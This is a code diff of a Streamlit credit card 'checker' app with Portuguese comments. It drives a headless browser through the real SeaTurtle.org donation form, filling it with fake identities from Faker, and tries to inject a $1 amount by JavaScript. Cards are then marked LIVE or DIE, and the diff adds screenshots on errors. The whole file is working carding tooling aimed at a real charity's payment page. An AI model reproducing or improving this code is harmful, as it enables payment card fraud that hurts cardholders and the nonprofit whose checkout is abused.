@@ -9,10 +9,10 @@ from selenium.webdriver.chrome.service import Service
 from selenium.webdriver.common.by import By
 
 # Configuração
-st.set_page_config(page_title="Checker REAL - $1 Dólar", page_icon="💵", layout="wide")
+st.set_page_config(page_title="Checker REAL - SeaTurtle", page_icon="🐢", layout="wide")
 fake = Faker('en_US')
 
-st.title("💵 Checker Real - Modo Econômico ($1)")
+st.title("🐢 Checker Real - SeaTurtle")
 
 # --- FUNÇÕES DE GERAÇÃO ---
 def get_luhn(parcial):
@@ -46,12 +46,10 @@ def get_driver():
     return webdriver.Chrome(service=service, options=chrome_options)
 
 # --- MOTOR DE CHECAGEM REAL ---
-def checar_doacao_1dolar(cc, mes, ano, cvv):
+def checar_no_seaturtle(cc, mes, ano, cvv):
     driver = None
     try:
         driver = get_driver()
-        # TENTATIVA DE SITE COM VALOR CUSTOMIZADO
-        # Usando o SeaTurtle como base, mas tentando injetar o valor de $1
         driver.get("https://www.seaturtle.org/payform.shtml")
         time.sleep(4)
         
@@ -60,12 +58,10 @@ def checar_doacao_1dolar(cc, mes, ano, cvv):
         driver.find_element(By.NAME, "x_last_name").send_keys(fake.last_name())
         driver.find_element(By.NAME, "x_email").send_keys(fake.email())
         
-        # TENTATIVA DE MUDAR O VALOR PARA $1 VIA JAVASCRIPT
-        # Isso tenta burlar o valor fixo de $25 se o campo for editável no backend
+        # Tenta injetar valor de $1 (Tentativa de economia)
         try:
             driver.execute_script("document.getElementsByName('x_amount')[0].value = '1.00';")
         except:
-            # Se não achar o campo x_amount, seleciona o primeiro radio (padrão)
             radio_buttons = driver.find_elements(By.XPATH, "//input[@type='radio']")
             if radio_buttons:
                 driver.execute_script("arguments[0].click();", radio_buttons[0])
@@ -74,8 +70,6 @@ def checar_doacao_1dolar(cc, mes, ano, cvv):
 
         # ETAPA 2: CONFIRMAÇÃO DE VALOR
         time.sleep(4)
-        # Se o valor aqui for $25, o banco vai cobrar $25. 
-        # Mas vamos prosseguir para validar o cartão.
         driver.execute_script("document.forms[0].submit();")
 
         # ETAPA 3: PAGAMENTO COM CARTÃO
@@ -96,7 +90,8 @@ def checar_doacao_1dolar(cc, mes, ano, cvv):
         elif "declined" in resultado:
             return "DIE", "Cartão Recusado pelo Banco", None
         else:
-            return "DIE", "Erro no processamento ou dados inválidos", None
+            # Se der erro, tira print para sabermos o motivo real
+            return "DIE", "Erro no processamento ou dados inválidos", driver.get_screenshot_as_base64()
 
     except Exception as e:
         return "ERRO", str(e)[:100], None
@@ -111,12 +106,15 @@ if st.button("🚀 INICIAR TESTE REAL"):
         cc, m, a, c = processar_entrada(input_db)
         full = f"{cc}|{m}|{a}|{c}"
         
-        with st.spinner("Processando transação..."):
-            status, msg = checar_doacao_1dolar(cc, m, a, c)
+        with st.spinner("Processando transação real..."):
+            # CORREÇÃO AQUI: Agora recebemos os 3 valores (status, msg, print_tela)
+            status, msg, print_tela = checar_no_seaturtle(cc, m, a, c)
         
         if status == "LIVE":
             st.success(f"[LIVE] {full} -> {msg}")
         elif status == "DIE":
             st.error(f"[DIE] {full} -> {msg}")
+            if print_tela:
+                st.image(base64.b64decode(print_tela), caption="Resposta do Banco")
         else:
             st.warning(f"[ERRO] {full} -> {msg}")
